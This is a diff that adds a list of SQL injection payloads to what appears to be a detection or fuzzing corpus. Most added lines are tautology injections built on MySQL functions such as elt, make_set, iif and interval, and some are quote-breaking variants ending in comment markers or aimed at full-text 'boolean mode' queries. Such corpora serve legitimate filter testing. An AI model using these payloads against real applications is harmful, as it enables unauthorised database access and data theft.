@@ -994,3 +994,36 @@ x 'is not null and' 1
 the sign 'like binary' 1
 red shoes 'and -' x
 red shoes 'or -' now
+1 or elt(7425=7425,8842)
+1 or make_set(8486=8486,6544)
+0 or elt(1=1,2)
+(1589=1589)*1
+(1589=1589)*2
+if(5=5,1,0)
+1 or iif(1=1,1,0)
+iif(3=3,2,0)
+1 or interval(3>2,1)
+1 or greatest(1=1,0)
+1 or coalesce(1=1,0)
+1 or nullif(1=1,0)
+1 or sign(2>1)
+1 or abs(2>1)
+1 or ifnull(2>1,0)
+1 or field(1,2=2)
+1 or least(1=1,2)
+1 or concat(1=1,2)
+1 or trim(1=1)
+1 or max(1=1,0)
+1 or min(2=2,3)
+1 or ceil(1=1)
+1 or bool(1=1)
+1 or least(5=5,7=7)
+1 or round(6=6)
+-7324) or make_set(8486=8486,6544) or (1=2
+1' or elt(1=1,2)-- 
+1' or make_set(3=3,4)#
+' or round(6=6)-- 
+1' in boolean mode) or 1=1#
+1' in boolean mode) or 2006=2006-- 
+1' in natural language mode) or 1=1-- 
+1') or 1=1 in (1)#
